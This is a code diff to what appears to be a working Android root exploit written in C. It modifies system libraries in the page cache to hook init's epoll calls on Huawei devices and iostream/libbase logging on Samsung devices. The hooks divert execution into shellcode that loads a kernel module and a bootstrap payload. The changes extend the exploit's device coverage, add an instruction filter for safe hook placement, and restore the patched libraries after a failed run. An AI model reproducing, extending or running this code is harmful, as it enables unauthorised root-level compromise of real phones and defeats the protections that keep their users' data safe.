@@ -38,7 +38,10 @@ struct PatchRestore {
     int         valid;
 };
 
-static struct PatchRestore g_libcxx_r;
+/* One restore state per hook site. The page-cache patches land in place, so
+ * a failed run restores every hook it placed before giving up. */
+static struct PatchRestore g_hook_restore[8];
+static int                g_hook_count;
 
 /* IV = AES256_ECB_DEC(key, old_content) XOR desired
  * When kernel CBC-decrypts: plaintext = AES_DEC(key, ciphertext) XOR IV
@@ -567,19 +570,70 @@ static int patch_ko(void) {
 }
 
 static void cleanup(void) {
-    if (!g_libcxx_r.valid) return;
+    if (!g_hook_count) return;
     printf("\n=== cleanup ===\n");
-    printf("restoring trampoline in %s\n", g_libcxx_r.lib);
-    patch_file_cbc(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_orig, 16,
-                   (size_t)g_libcxx_r.tramp_aligned, 0);
-    printf("restoring shellcode in %s\n", g_libcxx_r.lib);
-    patch_file_cbc(g_libcxx_r.lib, g_libcxx_r.shell_orig, g_libcxx_r.shell_padded,
-                   (size_t)g_libcxx_r.shell_off, 0);
+    for (int i = 0; i < g_hook_count; i++) {
+        struct PatchRestore *r = &g_hook_restore[i];
+        if (!r->valid) continue;
+        printf("restoring trampoline in %s\n", r->lib);
+        patch_file_cbc(r->lib, (char *)r->tramp_orig, 16,
+                       (size_t)r->tramp_aligned, 0);
+        printf("restoring shellcode in %s\n", r->lib);
+        patch_file_cbc(r->lib, r->shell_orig, r->shell_padded,
+                       (size_t)r->shell_off, 0);
+    }
 }
 
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
                      size_t shellcode_size);
+
+/*
+ * The displaced first instruction of a hook site is re-executed inside the
+ * shellcode blob, out of place. Anything PC-relative (branches, ADR/ADRP,
+ * literal loads) would resolve against the wrong address there, so such a
+ * site is refused and the next candidate is tried instead.
+ */
+static int insn_is_pcrelative(uint32_t in) {
+    if ((in & 0x7C000000) == 0x14000000) return 1;  /* B / BL */
+    if ((in & 0x7E000000) == 0x34000000) return 1;  /* CBZ / CBNZ */
+    if ((in & 0x7E000000) == 0x36000000) return 1;  /* TBZ / TBNZ */
+    if ((in & 0x9F000000) == 0x10000000) return 1;  /* ADR */
+    if ((in & 0x9F000000) == 0x90000000) return 1;  /* ADRP */
+    if ((in & 0x1F000000) == 0x18000000) return 1;  /* LDR literal (incl LDRSW, PRFM) */
+    if ((in & 0x1F000000) == 0x1C000000) return 1;  /* SIMD/FP LDR/STR literal */
+    return 0;
+}
+
+/*
+ * Hook sites, in priority order.
+ *
+ * The first two are the HOS trigger: Huawei init never logs through iostream,
+ * so the upstream Samsung trigger (ostream::sentry) never fires there - the
+ * first run died at "timeout" with no /dev/df marker. init's main loop, on
+ * the other hand, calls the epoll family through libc.so on every iteration,
+ * and a page-cache patch lands in place, so the already-running init hits the
+ * trampoline on its very next wait. uid==0 && tid==1 in the shellcode keeps
+ * the payload on init's main thread (default namespace) only.
+ *
+ * The last two keep the Samsung trigger working: OneUI init logs through
+ * iostream/libbase, and the orphan exit makes it do so.
+ */
+static const struct {
+    const char *lib;
+    const char *sym;
+    const char *why;
+} hook_candidates[] = {
+    { "/system/lib64/libc.so", "epoll_pwait",
+      "HOS trigger: init main loop passes through here every iteration" },
+    { "/system/lib64/libc.so", "epoll_wait",
+      "HOS trigger: epoll_wait may be its own wrapper or a tailcall" },
+    { "/system/lib64/libc++.so",
+      "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+      "Samsung trigger: OneUI init logs through iostream" },
+    { "/system/lib64/libbase.so", "_ZN7android4base10LogMessageD1Ev",
+      "Samsung fallback: libbase logging destructor" },
+};
 
 static int patch_hook(const char *lib, const char *sym,
                       char *stage_data, uint32_t stage_len, char *stage_start,
@@ -601,6 +655,12 @@ static int patch_hook(const char *lib, const char *sym,
         printf("failed to find offsets for %s\n", lib); free(buf); return 1;
     }
     printf("Found: hook=0x%lx shellcode=0x%lx len=%u\n", hook_off, shell_off, stage_len);
+
+    if (insn_is_pcrelative(first_insn)) {
+        printf("%s: first instruction at %s is pc-relative (0x%08x) - "
+               "unsafe to displace, skipping\n", lib, sym, first_insn);
+        free(buf); return 1;
+    }
 
     uint32_t hook_insn = BRANCH | (((shell_off + start_delta - hook_off) >> 2) & 0x3ffffff);
 
@@ -716,18 +776,36 @@ static int exploit(void) {
     int rc = 3;
     if (patch_helper()) goto done;
     if (patch_ko()) goto done;
-    int hook_rc = patch_hook("/system/lib64/libc++.so",
-                             "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
-    /* Target selection returns 1 before writing. libbase's logging destructor
-     * also runs when init reaps an orphan, and may have more executable slack. */
-    if (hook_rc == 1)
-        hook_rc = patch_hook("/system/lib64/libbase.so",
-                             "_ZN7android4base10LogMessageD1Ev",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
-    if (hook_rc) goto done;
+    /* Target selection returns 1 before writing; a pc-relative first
+     * instruction is also skipped. Every hook that lands is kept in
+     * g_hook_restore so cleanup can restore it - the shellcode's /dev/df
+     * mutex makes multiple hooks safe (first fire wins, the rest return). */
+    int hooked = 0;
+    for (size_t i = 0;
+         i < sizeof(hook_candidates) / sizeof(hook_candidates[0]);
+         i++) {
+        struct PatchRestore *r = &g_hook_restore[g_hook_count];
+        memset(r, 0, sizeof(*r));
+        printf("hook %zu/%zu: %s :: %s\n  (%s)\n",
+               i + 1, sizeof(hook_candidates) / sizeof(hook_candidates[0]),
+               hook_candidates[i].lib, hook_candidates[i].sym,
+               hook_candidates[i].why);
+        int hrc = patch_hook(hook_candidates[i].lib, hook_candidates[i].sym,
+                             libcxx_data, libcxx_len, libcxx_start,
+                             libcxx_first_inst_copy, r);
+        if (hrc == 0) {
+            hooked++;
+            g_hook_count++;
+        } else if (hrc < 0) {
+            printf("hook %s hard failure - stopping hook attempts\n",
+                   hook_candidates[i].lib);
+            break;
+        }
+    }
+    if (!hooked) {
+        printf("no hook site accepted - the payload has no trigger\n");
+        goto done;
+    }
 
     rc = 2;
     usleep(500000);
@@ -740,7 +818,8 @@ static int exploit(void) {
         const char *msg;
         int         rc;
     } markers[] = {
-        { "/dev/df",    "libc++: loading custom module",                    -1 },
+        { "/dev/df",    "payload trigger fired (init tid1, /dev/df mutex)", -1 },
+        { "/dev/dfie0", "shellcode: every insmod exec path failed",          -1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
